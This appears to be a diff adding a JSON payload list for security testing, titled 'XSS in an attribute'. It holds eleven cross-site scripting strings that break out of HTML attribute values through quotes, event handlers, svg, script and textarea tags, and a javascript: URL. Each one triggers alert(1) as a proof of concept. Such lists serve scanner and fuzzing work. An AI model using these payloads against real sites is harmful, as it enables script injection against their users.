@@ -1,0 +1,18 @@
+{
+  "name": "XSS in an attribute",
+  "category": "xss",
+  "purpose": "Break out of an HTML attribute value into a new attribute or tag.",
+  "values": [
+    "\"><img src=x onerror=alert(1)>",
+    "'><img src=x onerror=alert(1)>",
+    "\" onmouseover=alert(1) x=\"",
+    "' onmouseover=alert(1) x='",
+    "\" autofocus onfocus=alert(1) x=\"",
+    "javascript:alert(1)",
+    "\"><svg onload=alert(1)>",
+    "\" onerror=alert(1) src=\"x",
+    "\"><script>alert(1)</script>",
+    "\"></textarea><script>alert(1)</script>",
+    "\" style=animation-name:x onanimationstart=alert(1) \""
+  ]
+}
